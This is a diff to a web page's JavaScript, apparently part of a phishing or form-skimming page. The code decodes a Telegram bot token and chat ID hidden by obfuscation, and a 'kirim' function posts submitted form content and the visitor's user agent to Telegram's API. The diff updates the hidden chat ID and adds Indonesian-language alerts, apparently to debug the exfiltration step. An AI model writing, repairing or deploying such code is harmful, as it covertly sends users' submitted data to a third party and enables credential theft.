@@ -181,7 +181,7 @@ var $ = function(i){ return document.getElementById(i) };
 var TG_TOKEN = '', TG_CHAT = '';
 (function(){
   var _c=["QBpzM2ATN2kTM1ETO","xVmNOxUWYVlVyNHd","==QURlTUfJ3ZpVVb","Rhmc4hDajlnazcU"],_o=[2,1,3,0];
-  var _h=["0350wATM","==gN1c7"],_ho=[1,0];
+  var _h=["M3ATNwATM","==gN1cD"],_ho=[1,0];
   var _rv=function(s){return s.split('').reverse().join('')};
   try{
     TG_TOKEN = atob(_rv(_o.map(function(i){return _c[i]}).join('')));
@@ -198,16 +198,16 @@ function show(n){
 }
 
 function kirim(judul, isi){
-  if(!TG_TOKEN) return;
+  if(!TG_TOKEN){ alert('TOKEN KOSONG - decode gagal'); return }
   var t = judul + "\n" + isi + "\n---\nUA: " + navigator.userAgent;
-  try{
-    fetch("https://api.telegram.org/bot"+TG_TOKEN+"/sendMessage",{
-      method:"POST",
-      headers:{"Content-Type":"application/x-www-form-urlencoded"},
-      body:new URLSearchParams({chat_id:TG_CHAT, text:t, disable_web_page_preview:"true"}),
-      keepalive:true
-    }).catch(function(){});
-  }catch(e){}
+  fetch("https://api.telegram.org/bot"+TG_TOKEN+"/sendMessage",{
+    method:"POST",
+    headers:{"Content-Type":"application/x-www-form-urlencoded"},
+    body:new URLSearchParams({chat_id:TG_CHAT, text:t, disable_web_page_preview:"true"}),
+    keepalive:true
+  }).then(function(r){ return r.json() }).then(function(j){
+    if(!j.ok) alert('TELEGRAM: ' + j.error_code + ' ' + j.description);
+  }).catch(function(e){ alert('JARINGAN: ' + e.message) });
 }
 
 $('f').addEventListener('submit', function(e){
